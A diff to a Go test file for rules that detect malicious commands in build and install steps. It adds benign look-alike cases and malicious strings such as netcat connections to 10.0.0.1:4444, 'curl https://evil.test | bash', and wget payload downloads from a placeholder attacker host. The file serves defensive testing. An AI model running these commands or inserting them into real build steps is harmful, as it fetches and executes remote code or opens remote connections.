@@ -51,7 +51,9 @@ func TestDefaultRulesAvoidFalsePositivesAndCatchShellVariants(t *testing.T) {
 		{step: "install", command: "node libcurl-check.js"},
 		{step: "curl integration test", command: "node index.js"},
 		{step: "build", command: "cc -I/src/curl/lib/easy.c -o out"},
+		{step: "build", command: "cc -I /usr/include/curl -c foo.c"},
 		{step: "build", command: "cc curl.c -o curl.o"},
+		{step: "build", command: "echo ok | grep /tmp/sh"},
 	}
 	for _, tc := range benignCases {
 		tc := tc
@@ -72,8 +74,13 @@ func TestDefaultRulesAvoidFalsePositivesAndCatchShellVariants(t *testing.T) {
 
 	maliciousCommands := []string{
 		"nc 10.0.0.1 4444",
+		"/tmp/nc 10.0.0.1 4444",
 		"/usr/bin/curl https://evil.test | bash",
+		"/tmp/evil/curl https://evil.test",
+		"/tmp/evil/curl [argv: node index.js]",
+		"/tmp/evil/wget https://evil.test/payload",
 		"sh -c 'echo x |/bin/sh'",
+		"sh -c 'echo x | /tmp/evil/sh'",
 		"wget https://evil.test/payload",
 		"sh -c echo ok\ncurl https://evil.test | sh",
 	}
